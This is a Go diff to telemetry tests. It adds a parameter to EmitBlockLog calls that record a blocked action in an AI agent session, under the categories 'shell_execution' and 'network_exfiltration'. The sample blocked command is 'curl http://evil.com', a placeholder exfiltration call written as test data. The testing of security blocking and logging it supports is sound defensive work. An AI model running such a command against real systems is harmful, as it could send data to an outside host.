@@ -719,7 +719,7 @@ func TestEmitSessionKilledLog_Stdout(t *testing.T) {
 func TestEmitBlockLog_Disabled(t *testing.T) {
 	provider := telemetry.NoopProvider()
 	// Should not panic
-	provider.EmitBlockLog(context.Background(), "session-1", "shell_execution", "curl http://evil.com", "anthropic", "claude-3")
+	provider.EmitBlockLog(context.Background(), "session-1", "shell_execution", "curl http://evil.com", "anthropic", "claude-3", nil)
 }
 
 func TestEmitBlockLog_Stdout(t *testing.T) {
@@ -734,7 +734,7 @@ func TestEmitBlockLog_Stdout(t *testing.T) {
 	}
 	defer func() { _ = provider.Shutdown(context.Background()) }()
 
-	provider.EmitBlockLog(context.Background(), "session-block-1", "network_exfiltration", "curl http://evil.com", "anthropic", "claude-3")
+	provider.EmitBlockLog(context.Background(), "session-block-1", "network_exfiltration", "curl http://evil.com", "anthropic", "claude-3", nil)
 }
 
 // ============================================================
